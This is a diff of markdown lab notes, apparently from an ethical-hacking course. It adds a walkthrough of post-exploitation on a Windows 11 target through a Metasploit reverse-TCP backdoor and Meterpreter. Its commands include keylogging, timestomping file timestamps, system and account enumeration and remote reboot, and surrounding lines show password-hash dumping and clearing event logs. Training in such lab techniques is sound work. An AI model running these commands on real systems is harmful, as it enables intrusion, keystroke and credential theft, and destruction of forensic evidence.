@@ -126,11 +126,12 @@ exploit -j -z
 # Start up Apache HTTPD and share/download/run <malicious file> on Windows.
 cp /home/attacker/Desktop/<malicious file> /var/www/html/share/ 
 
-# Back to Metasploit
+# Back to Metasploit and launch Meterpreter shell
 sessions -i 1
 ```
 
-## Hacking by BeRoot and Seatbelt
+## Escalate Privileges using Privilege Escalation Tools and Exploit Client-Side Vulnerabilities
+
 Hacking by the following tools:
 - https://github.com/AlessandroZ/BeRoot
 - https://github.com/GhostPack/Seatbelt
@@ -196,4 +197,72 @@ run post/windows/gather/smart_hashdump
 
 # Clear the event logs
 clearev
+```
+
+## Hack a Windows Machine using Metasploit and Perform Post-Exploitation using Meterpreter
+
+```bash
+# Prepare "C:\Users\Admin\Downloads\Secret.txt" with secret content on Windows 11.
+
+# Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "Backdoor.exe".
+# Make sure that both the "Backdoor.exe" and "Secret.txt" files are stored in the same directory (here, "Downloads").
+
+# Collect target system information
+sysinfo
+ipconfig
+getuid
+pwd
+ls
+cat Secret.txt
+
+# Change the MACE (modified, accessed, created, entry) attributes.
+# Modified (-m), Accessed (-a), Created (-c), and Entry Modified (-e).
+timestomp Secret.txt -v
+timestomp Secret.txt -m "02/11/2018 08:10:03"
+timestomp Secret.txt -v
+
+# Changing directories
+cd
+pwd
+cd C:/
+pwd
+
+# Locate files
+search -f pagefile.sys
+
+# key-logging
+keyscan_start
+
+# Login Windows, start text editor, and type something. Then, go back to Parrot Security.
+
+# Dumps all captured keystrokes
+keyscan_dump
+
+# Check user's idle time
+idletime
+
+# Open a shell in meterpreter
+shell
+
+# Retrieve the directory names with hidden attributes
+dir /a:h
+
+# List all the available services
+sc queryex type=service state=all
+
+# Check firewall
+netsh firewall show state
+netsh firewall show config
+
+# Check installed software
+wmic /node:"" product get name,version,vendor
+
+# Check processor’s details
+wmic cpu get
+
+# Retrieve login names and SIDs
+wmic useraccount get name,sid
+
+# Reboot the target system
+wmic os where Primary='TRUE' reboot
 ```
